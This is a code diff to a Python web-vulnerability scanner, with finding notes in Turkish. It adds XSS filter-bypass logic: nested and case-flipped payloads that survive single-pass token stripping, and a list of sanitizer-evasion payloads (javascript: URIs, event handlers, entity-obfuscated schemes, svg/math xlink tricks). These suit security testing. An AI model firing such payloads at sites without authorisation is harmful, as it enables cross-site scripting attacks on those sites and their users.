@@ -1,6 +1,7 @@
 from __future__ import annotations
 
 import hashlib
+import html as html_mod
 import concurrent.futures as cf
 import itertools
 import re
@@ -379,6 +380,9 @@ def _blocked_resp(pr, base_code):
     return pr is None or _is_block(pr, base_code)
 
 
+_JS_ESC_RE = re.compile(r"\\u00([0-9a-fA-F]{2})|\\x([0-9a-fA-F]{2})")
+
+
 def _payload_landed(body, p, ctx, require_tag=False, ct=""):
     if require_tag:
         ctl = ct.lower()
@@ -392,6 +396,14 @@ def _payload_landed(body, p, ctx, require_tag=False, ct=""):
             d2 = unquote(d1)
             if d2 != d1:
                 forms.append(d2)
+    if "&" in p and ";" in p:
+        e1 = html_mod.unescape(p)
+        if e1 != p:
+            forms.append(e1)
+    if "\\u00" in p or "\\x" in p:
+        j1 = _JS_ESC_RE.sub(lambda m: chr(int(m.group(1) or m.group(2), 16)), p)
+        if j1 != p:
+            forms.append(j1)
     for f in forms:
         if not detect.payload_lands(body, f, ctx):
             continue
@@ -791,6 +803,169 @@ def _tag_mode(send, mk, pr, payloads_list):
     return {"working": working, "status": last[0], "body": last[1], "probes": seen}
 
 
+STRIP_TOKENS = ("<script", "</script", "<img", "<svg", "<iframe", "<details", "onerror=",
+                "onload=", "ontoggle=", "javascript:", "alert(", "alert")
+STRIP_BASES = ("<script>alert(1)</script>", "<img src=x onerror=alert(1)>",
+               "<svg onload=alert(1)>", "<details open ontoggle=alert(1)>",
+               "<iframe src=javascript:alert(1)>")
+STRIP_MAX = 14
+STRIP_BLOCKS = 3
+
+
+def _nest(tok, inner=None):
+    k = max(1, len(tok) // 2)
+    return tok[:k] + (inner or tok) + tok[k:]
+
+
+def _flip(tok):
+    out = []
+    up = True
+    for ch in tok:
+        out.append(ch.upper() if (ch.isalpha() and up) else ch)
+        if ch.isalpha():
+            up = not up
+    return "".join(out)
+
+
+def _strip_variants(base, gone):
+    here = [t for t in gone if t in base]
+    if not here:
+        return []
+    out = []
+
+    def apply(fn):
+        v = base
+        for t in sorted(here, key=len, reverse=True):
+            v = v.replace(t, "\x00".join(t))
+        for t in sorted(here, key=len, reverse=True):
+            v = v.replace("\x00".join(t), fn(t))
+        if v != base and v not in out:
+            out.append(v)
+
+    apply(_nest)
+    for u in gone:
+        apply(lambda t, _u=u: _nest(t, _u) if t != _u else _nest(t))
+    apply(_flip)
+    return out
+
+
+def _strip_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or not pr.get("refs"):
+        return None
+    if not (pr.get("char_map") or {}).get("<", False):
+        return None
+    end = mk[::-1]
+    r = send(mk + "|" + "|".join(STRIP_TOKENS) + "|" + end)
+    if r is None or _is_block(r):
+        return None
+    try:
+        body = r.text or ""
+    except Exception:
+        return None
+    a = body.find(mk + "|")
+    b = body.find(end, a + 1) if a >= 0 else -1
+    if a < 0 or b < 0:
+        return None
+    seg = body[a + len(mk) + 1:b].lower()
+    gone = [t for t in STRIP_TOKENS if t not in seg]
+    if "alert(" in gone and "alert" not in gone:
+        gone = [t for t in gone if t != "alert("] + ["alert("]
+    if not gone or len(gone) == len(STRIP_TOKENS):
+        return None
+    working = []
+    blocks = 0
+    sent = 0
+    last = (r.status_code, body)
+    plan = [(base, _strip_variants(base, gone)) for base in STRIP_BASES]
+    done = set()
+    for rank in range(8):
+        for base, vs in plan:
+            if base in done or rank >= len(vs) or sent >= STRIP_MAX or blocks >= STRIP_BLOCKS:
+                continue
+            sent += 1
+            pr2 = send(vs[rank])
+            if pr2 is None:
+                continue
+            if _is_block(pr2):
+                blocks += 1
+                continue
+            try:
+                txt = pr2.text or ""
+            except Exception:
+                continue
+            if _tag_landed(txt, base) and detect.payload_lands(txt, base, "html"):
+                working.append(vs[rank])
+                done.add(base)
+                last = (pr2.status_code, txt)
+    if not working:
+        return None
+    return {"working": working, "status": last[0], "body": last[1], "gone": gone}
+
+
+SANITIZER_PROBE = '<b>%s</b><a href="/%s">%s</a>'
+SANITIZER_BLOCKS = 3
+SANITIZER_SET = (
+    '<a href=javascript:alert(1)>x</a>',
+    '<a href="javascript:alert(1)">x</a>',
+    '<img src=x onerror=alert(1)>',
+    '<svg onload=alert(1)>',
+    '<details open ontoggle=alert(1)>x</details>',
+    '<b onclick=alert(1)>x</b>',
+    '<a href="&#106;avascript:alert(1)">x</a>',
+    '<a href="jav&#x09;ascript:alert(1)">x</a>',
+    '<a href=" javascript:alert(1)">x</a>',
+    '<iframe src=javascript:alert(1)></iframe>',
+    '<form action=javascript:alert(1)><button>x</button></form>',
+    '<math><a xlink:href=javascript:alert(1)>x</a></math>',
+    '<svg><a xlink:href=javascript:alert(1)><text x=10 y=20>x</text></a></svg>',
+    '<img src=x onerror=alert(1)//',
+)
+
+
+def _sanitizer_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or not pr.get("refs"):
+        return None
+    if (pr.get("char_map") or {}).get("<", False):
+        return None
+    r = send(SANITIZER_PROBE % (mk, mk, mk))
+    if r is None or _is_block(r):
+        return None
+    try:
+        body = r.text or ""
+    except Exception:
+        return None
+    low = body.lower()
+    if ("<b>%s</b>" % mk) not in low and ('href="/%s"' % mk) not in low \
+            and ("href=/%s" % mk) not in low:
+        return None
+    working = []
+    blocks = 0
+    last = (r.status_code, body)
+    for p in SANITIZER_SET:
+        pr2 = send(p)
+        if pr2 is None:
+            continue
+        if _is_block(pr2):
+            blocks += 1
+            if blocks >= SANITIZER_BLOCKS:
+                break
+            continue
+        try:
+            txt = pr2.text or ""
+        except Exception:
+            continue
+        ct = _ctype(pr2)
+        if ct and not ("html" in ct or "svg" in ct or "xml" in ct):
+            continue
+        if _tag_landed(txt, p):
+            working.append(p)
+            last = (pr2.status_code, txt)
+    if not working:
+        return None
+    return {"working": working, "status": last[0], "body": last[1], "probes": True,
+            "sanitizer": True}
+
+
 def _tag_finding(url, param, mk, tm, method="GET"):
     cm = {c: True for c in detect.PROBE_TAIL}
     f = _finding(method, url, param, _synthetic_refs(["html"]), cm, tm["working"],
@@ -798,6 +973,15 @@ def _tag_finding(url, param, mk, tm, method="GET"):
     f["how"] = "tag-probe"
     f["probe"] = "tag"
     f["note"] = "duz isaret yansimadi; etiket bicimli girdi yansidi"
+    if tm.get("gone"):
+        f["probe"] = "strip"
+        f["how"] = "strip-bypass"
+        f["note"] = ("suzgec su parcalari tek geciste siliyor: %s; ic ice yazilan yuk "
+                     "silindikten sonra calisir halde kaldi" % ", ".join(tm["gone"][:8]))
+    if tm.get("sanitizer"):
+        f["probe"] = "sanitizer"
+        f["note"] = ("temizleyici bazi etiketlere izin veriyor; tehlikeli oznitelik "
+                     "ya da adres semasi suzulmeden gecti")
     return f
 
 
@@ -831,8 +1015,15 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
                 blocked_out.append(name)
         f = _build_finding(pr, "GET", url, name, mk,
                            payloads_list, send, client, evade, recall)
+        if f is not None and f.get("how") == "reflected-context" and not f.get("waf_cutoff"):
+            tm = _strip_mode(send, mk, pr)
+            if tm is not None:
+                f = _tag_finding(url, name, mk, tm)
+                _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
+                           "bulgu", f, working=tm["working"])
         if f is None and not recall:
-            tm = _tag_mode(send, mk, pr, payloads_list)
+            tm = (_tag_mode(send, mk, pr, payloads_list) or _sanitizer_mode(send, mk, pr)
+                  or _strip_mode(send, mk, pr))
             if tm is not None:
                 f = _tag_finding(url, name, mk, tm)
                 _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
@@ -919,8 +1110,15 @@ def scan_form(client, action, fields, payloads_list=None, blind=None, evade=Fals
         pr = _probe_reflection(send, mk, recall)
         f = _build_finding(pr, method, action, name, mk,
                            payloads_list, send, client, evade, recall)
+        if f is not None and f.get("how") == "reflected-context" and not f.get("waf_cutoff"):
+            tm = _strip_mode(send, mk, pr)
+            if tm is not None:
+                f = _tag_finding(action, name, mk, tm, method)
+                _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
+                           "bulgu", f, working=tm["working"])
         if f is None and not recall:
-            tm = _tag_mode(send, mk, pr, payloads_list)
+            tm = (_tag_mode(send, mk, pr, payloads_list) or _sanitizer_mode(send, mk, pr)
+                  or _strip_mode(send, mk, pr))
             if tm is not None:
                 f = _tag_finding(action, name, mk, tm, method)
                 _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
@@ -1163,6 +1361,11 @@ def _html_like(resp, body):
     return "<html" in head or "<script" in head or "<!doctype html" in head
 
 
+_FRAMEWORK_ATTR_RE = re.compile(r"\b(ng-app|data-ng-app|ng-controller|v-html|v-bind|x-data|"
+                                r"data-reactroot|ng-bind-html|hx-get|hx-post)\b", re.IGNORECASE)
+_CODE_SHAPE_RE = re.compile(r"\"(?:\\.|[^\"\\\n])*\"|'(?:\\.|[^'\\\n])*'|`[^`]*`|\d+|\s+")
+
+
 def _dom_pass(client, urls, pages_out=None, max_js=12):
     from .state import dom_key
     out = []
@@ -1194,9 +1397,11 @@ def _dom_pass(client, urls, pages_out=None, max_js=12):
         sig_parts = []
         for src in detect.script_srcs(mbody):
             jsurl = refine.safe_join(u, src)
-            if not jsurl or not jsurl.startswith("http") or _skip_js(jsurl):
+            if not jsurl or not jsurl.startswith("http"):
                 continue
             sig_parts.append(jsurl.split("?")[0].split("#")[0])
+            if _skip_js(jsurl):
+                continue
             if n_js >= max_js:
                 break
             n_js += 1
@@ -1224,8 +1429,11 @@ def _dom_pass(client, urls, pages_out=None, max_js=12):
         if pages_out is not None:
             inline = sorted(set(str(h.get("sources")) + str(h.get("sinks"))
                                 for h in hits if not h.get("script")))
+            code = _CODE_SHAPE_RE.sub("", " ; ".join(detect.SCRIPT_RE.findall(mbody)))[:200000]
+            code += "#" + ",".join(sorted(set(m.lower() for m in _FRAMEWORK_ATTR_RE.findall(mbody))))
             sig = hashlib.md5(("|".join(sorted(set(sig_parts))) + "#"
-                               + "|".join(inline)).encode("utf-8", "replace")).hexdigest()[:12]
+                               + "|".join(inline) + "#" + code).encode("utf-8", "replace")
+                              ).hexdigest()[:12]
             pages_out.append({"url": u, "params": names[:60], "path_src": flags[0],
                               "ref_src": flags[1], "origin_hints": list(flags[2]),
                               "lead": len(hits), "sig": sig})
